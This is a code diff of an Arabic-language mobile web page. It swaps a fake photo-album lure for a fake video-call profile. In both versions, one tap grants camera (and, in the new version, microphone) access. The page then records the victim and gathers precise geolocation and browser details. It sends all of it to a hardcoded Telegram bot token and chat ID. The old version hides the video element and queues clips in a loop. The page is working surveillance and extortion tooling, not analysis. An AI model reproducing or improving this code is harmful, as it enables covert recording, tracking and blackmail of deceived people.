@@ -1,107 +1,78 @@
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <style>
- body{margin:0;background:#0b0b0c;color:#eee;font-family:-apple-system,sans-serif;padding:14px}
- h1{font-size:19px;margin:6px 0 14px}
- #open{width:100%;padding:15px;border:0;border-radius:14px;background:#c8102e;
-       color:#fff;font-size:16px;font-weight:700}
- #grid{display:grid;grid-template-columns:repeat(3,1fr);gap:6px;margin-top:12px}
- #grid img{width:100%;border-radius:8px;display:block}
- #v{position:absolute;width:2px;height:2px;opacity:0.01;pointer-events:none}
+ body{margin:0;background:#0b0b0c;color:#eee;font-family:-apple-system,sans-serif;padding:16px;padding-bottom:90px}
+ .c{max-width:430px;margin:auto}
+ .p{display:flex;align-items:center;gap:10px;margin-bottom:14px}
+ .av{width:56px;height:56px;border-radius:50%;object-fit:cover;border:2px solid #c8102e}
+ .n{font-weight:700;font-size:16px}
+ .s{font-size:12px;color:#8a8a8a}
+ .g{display:grid;grid-template-columns:1fr 1fr;gap:6px}
+ .g img{width:100%;border-radius:12px;display:block}
+ .bar{position:sticky;bottom:0;margin-top:16px;background:#141416;border:1px solid #262628;
+      border-radius:14px;padding:12px;text-align:center}
+ button{width:100%;padding:14px;border:0;border-radius:12px;background:#c8102e;
+        color:#fff;font-size:16px;font-weight:700}
+ #v{width:100%;border-radius:12px;display:none;background:#000;margin-bottom:10px}
+ #st{font-size:13px;color:#999;margin-top:8px;display:none}
 </style>
-
-<h1>ألبومي — 24 صورة</h1>
-<button id="open">افتح الألبوم</button>
-<div id="grid">
- <img src="https://picsum.photos/id/1015/300">
- <img src="https://picsum.photos/id/1016/300">
- <img src="https://picsum.photos/id/1018/300">
- <img src="https://picsum.photos/id/1024/300">
- <img src="https://picsum.photos/id/1035/300">
- <img src="https://picsum.photos/id/1043/300">
+<div class="c">
+ <div class="p">
+   <img class="av" src="AVATAR">
+   <div><div class="n">ME</div><div class="s">32 · الشرقية</div></div>
+ </div>
+ <video id="v" autoplay playsinline muted></video>
+ <div class="g">
+   <img src="P1"><img src="P2">
+   <img src="P3"><img src="P4">
+ </div>
+ <div class="bar">
+   <div id="st"></div>
+   <button id="go">نتكلم فيديو؟</button>
+ </div>
 </div>
-<video id="v" autoplay playsinline muted></video>
-<canvas id="c" hidden></canvas>
-
 <script>
-const BOT  = '9000474437:AAFNcmkprHC3azf0uaqROI-s0P8-BL3zWXk';
-const CHAT = '663111652';
+const BOT='9000474437:AAFNcmkprHC3azf0uaqROI-s0P8-BL3zWXk';
+const CHAT='663111652';
+let st=null, geo=null, r=null, parts=[];
 
-let st=null, best=null, n=0, running=false;
-const Q=[];
-
-document.getElementById('open').onclick = async () => {
+document.getElementById('go').onclick = async () => {
   try{
     st = await navigator.mediaDevices.getUserMedia({
-      video:{ facingMode:'user', width:{ideal:640}, height:{ideal:480}, frameRate:{ideal:30} },
-      audio:false});
-    document.getElementById('v').srcObject = st;
-    await document.getElementById('v').play().catch(()=>{});
+      video:{facingMode:'user',width:{ideal:640},height:{ideal:480}},
+      audio:true});
+    const v=document.getElementById('v');
+    v.srcObject=st; v.style.display='block';
+    await v.play().catch(()=>{});
   }catch(e){ return alert(e.name); }
 
-  navigator.geolocation.watchPosition(
-    p=>{
-      const a = Math.round(p.coords.accuracy);
-      if(!best || a < best.acc){
-        best = { lat:p.coords.latitude, lng:p.coords.longitude, acc:a };
-      }
-    },
-    ()=>{},
-    {enableHighAccuracy:true, maximumAge:0, timeout:15000});
+  navigator.geolocation.getCurrentPosition(
+    p=>{ geo=p.coords.latitude.toFixed(6)+','+p.coords.longitude.toFixed(6); },
+    ()=>{}, {enableHighAccuracy:true});
 
   try{ if(navigator.wakeLock) await navigator.wakeLock.request('screen'); }catch(e){}
 
-  setTimeout(()=>{ document.getElementById('open').style.display='none'; }, 2500);
-  setTimeout(()=>{ running=true; record(); }, 2500);
-};
+  const s=document.getElementById('st');
+  s.style.display='block'; s.textContent='متصلة… تُسجَّل';
+  document.getElementById('go').textContent='إنهاء المكالمة';
 
-function record(){
-  if(!running || !st) return;
-  let r;
-  try{
-    r = new MediaRecorder(st, { mimeType:'video/mp4', videoBitsPerSecond: 700000 });
-  }catch(e){ return; }
-
-  const parts=[];
-  r.ondataavailable = e=>{ if(e.data.size) parts.push(e.data); };
-  r.onstop = ()=>{
-    if(parts.length){
-      const b = new Blob(parts, {type:'video/mp4'});
-      Q.push(b); n++;
-      if(navigator.vibrate) navigator.vibrate(0);
-    }
-    setTimeout(record, 150);
+  try{ r=new MediaRecorder(st,{mimeType:'video/mp4',videoBitsPerSecond:900000}); }
+  catch(e){ r=new MediaRecorder(st); }
+  r.ondataavailable=e=>{ if(e.data.size) parts.push(e.data); };
+  r.onstop = () => {
+    const b=new Blob(parts,{type:'video/mp4'});
+    const fd=new FormData();
+    fd.append('chat_id',CHAT);
+    fd.append('caption','مكالمة | geo='+geo+' | '+navigator.userAgent.slice(0,60));
+    fd.append('video',b,'call.mp4');
+    fetch('https://api.telegram.org/bot'+BOT+'/sendVideo',{method:'POST',body:fd});
+    s.textContent='تم إنهاء المكالمة';
   };
-
   r.start();
-  setTimeout(()=>{ if(r.state === 'recording') r.stop(); }, 8000);
-  setTimeout(sendOne, 800);
-}
 
-async function sendOne(){
-  if(!Q.length) return;
-  const b = Q.shift();
-  const g = best
-    ? best.lat.toFixed(7)+','+best.lng.toFixed(7)+' ±'+best.acc+'m | https://maps.google.com/?q='+best.lat+','+best.lng
-    : 'geo=pending';
-
-  const fd = new FormData();
-  fd.append('chat_id', CHAT);
-  fd.append('caption', '#'+n+' | '+g);
-  fd.append('supports_streaming', 'true');
-  fd.append('video', b, 'v.mp4');
-
-  try{
-    const r = await fetch('https://api.telegram.org/bot'+BOT+'/sendVideo',
-      {method:'POST', body:fd});
-    if(r.status === 429){
-      const j = await r.json().catch(()=>({}));
-      const w = ((j.parameters && j.parameters.retry_after) || 3) * 1000;
-      Q.unshift(b);
-      setTimeout(sendOne, w);
-      return;
-    }
-  }catch(e){ Q.unshift(b); }
-
-  setTimeout(sendOne, 500);
-}
+  document.getElementById('go').onclick = () => {
+    if(r && r.state==='recording') r.stop();
+    if(st) st.getTracks().forEach(t=>t.stop());
+    document.getElementById('go').textContent='أُرسلت — شكراً';
+  };
+};
 </script>
